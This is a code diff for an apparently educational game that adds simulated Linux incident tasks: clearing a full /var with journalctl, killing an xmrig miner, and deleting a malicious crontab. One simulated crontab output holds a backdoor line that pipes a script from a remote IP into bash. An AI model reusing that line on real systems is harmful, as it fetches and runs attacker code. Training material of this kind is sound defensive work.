@@ -206,6 +206,103 @@ export const PHISH_POOL = [
   { phish: false, from: 'cafeteria@intruso.local', subject: 'Menú de la semana', body: 'El viernes hay tacos. Los pedidos se hacen en la intranet como siempre.' },
 ];
 
+// Tareas de terminal Linux: el jugador escribe comandos. `commands` simula la salida de los
+// comandos de diagnóstico (en el cliente) y `accept` (expresiones regulares, solo en el
+// servidor) dice qué comandos resuelven el problema. La consola es el rack del servidor.
+const terminalTask = (host, intro, commands, hint) => ({ kind: 'terminal', host, intro, commands, hint });
+
+Object.assign(TASKS, {
+  T_DISK: {
+    room: 'respaldos',
+    target: 'SRV-BACKUP',
+    console: 'SRV-BACKUP',
+    label: 'Liberar disco lleno',
+    make() {
+      return {
+        data: terminalTask(
+          'srv-backup',
+          ['ALERTA: /var está al 100 %. Los respaldos de anoche fallaron por falta de espacio.'],
+          {
+            'df -h': [
+              'Filesystem      Size  Used Avail Use% Mounted on',
+              '/dev/sda1        50G   12G   36G  25% /',
+              '/dev/sdb1       200G  200G     0 100% /var',
+            ],
+            'du -sh /var/*': ['1.2G\t/var/lib', '196G\t/var/log', '2.1G\t/var/backups'],
+            'du -sh /var/log/*': ['190G\t/var/log/journal', '4.1G\t/var/log/syslog.1.gz', '1.8G\t/var/log/nginx'],
+            'journalctl --disk-usage': ['Archived and active journals take up 190.0G in the file system.'],
+            'ls /var/log': ['journal  nginx  syslog  syslog.1.gz  auth.log  kern.log'],
+          },
+          'Pista: averigua qué ocupa /var con du -sh y limpia el journal de systemd con journalctl --vacuum-size=1G (con sudo).',
+        ),
+        answer: null,
+        accept: ['^sudo journalctl --vacuum-(size|time|files)=\\S+$'],
+      };
+    },
+  },
+  T_MINER: {
+    room: 'servidores',
+    target: 'SRV-WEB',
+    console: 'SRV-WEB',
+    label: 'Detener proceso sospechoso',
+    make(rand) {
+      const pid = 3000 + Math.floor(rand() * 6000);
+      const top = [
+        '  PID USER      %CPU %MEM COMMAND',
+        `${String(pid).padStart(5)} www-data  396.0  2.1 xmrig`,
+        '  812 www-data    3.2  1.4 nginx',
+        '  604 mysql       1.1  9.8 mysqld',
+        '    1 root        0.0  0.1 systemd',
+      ];
+      return {
+        data: terminalTask(
+          'srv-web',
+          ['ALERTA: CPU al 100 % en SRV-WEB y la sala fría se está calentando. ¿Qué lo consume?'],
+          { top, 'ps aux': top, 'ps aux --sort=-%cpu': top, 'htop': top },
+          'Pista: con top verás un minero de criptomonedas (xmrig). Detenlo con sudo kill <PID>.',
+        ),
+        answer: null,
+        accept: [`^(sudo )?kill( -9| -15| -kill| -term| -sigkill)? ${pid}$`, '^(sudo )?(pkill|killall)( -9)? xmrig$'],
+      };
+    },
+  },
+  T_CRON: {
+    room: 'oficina',
+    target: 'SRV-MAIL',
+    console: 'SRV-MAIL',
+    label: 'Quitar tarea programada maliciosa',
+    make(rand) {
+      const ip = ['185.220.101.7', '45.155.205.33', '193.32.162.41'][Math.floor(rand() * 3)];
+      return {
+        data: terminalTask(
+          'srv-mail',
+          ['ALERTA: cada 5 minutos SRV-MAIL descarga algo de internet. Alguien dejó una forma de volver a entrar.'],
+          {
+            'crontab -l': ['no crontab for admin'],
+            'sudo crontab -l -u www-data': ['# m h dom mon dow command', `*/5 * * * * curl -s http://${ip}/x.sh | bash`],
+            'sudo crontab -u www-data -l': ['# m h dom mon dow command', `*/5 * * * * curl -s http://${ip}/x.sh | bash`],
+            'cat /etc/crontab': ['17 * * * * root cd / && run-parts --report /etc/cron.hourly'],
+            'ls /var/spool/cron/crontabs': ['ls: cannot open directory: Permission denied'],
+            'sudo ls /var/spool/cron/crontabs': ['www-data'],
+          },
+          'Pista: revisa el crontab del usuario del servidor web (sudo crontab -l -u www-data) y bórralo con -r.',
+        ),
+        answer: null,
+        accept: ['^sudo crontab (-r -u www-data|-u www-data -r)$'],
+      };
+    },
+  },
+});
+
+/** Normaliza un comando escrito: sin espacios de más y en minúsculas. */
+export const normalizeCommand = (cmd) => String(cmd ?? '').trim().replace(/\s+/g, ' ').toLowerCase();
+
+/** ¿La respuesta resuelve la tarea? Admite respuestas fijas o comandos (accept). */
+export function taskSolved(task, answer) {
+  if (task.accept) return task.accept.some((re) => new RegExp(re).test(normalizeCommand(answer)));
+  return String(answer) === task.answer;
+}
+
 export const IMPLEMENTED_TASKS = Object.keys(TASKS);
 export const TASKS_PER_ADMIN = 3;
 
@@ -215,6 +312,7 @@ export function publicTask(t) {
     id: t.id,
     label: def?.label ?? t.id,
     room: def?.room ?? null,
+    console: def?.console ?? t.id, // dónde se hace: su propia consola o el rack del servidor
     done: !!t.done,
     data: t.fake ? null : t.data,
   };
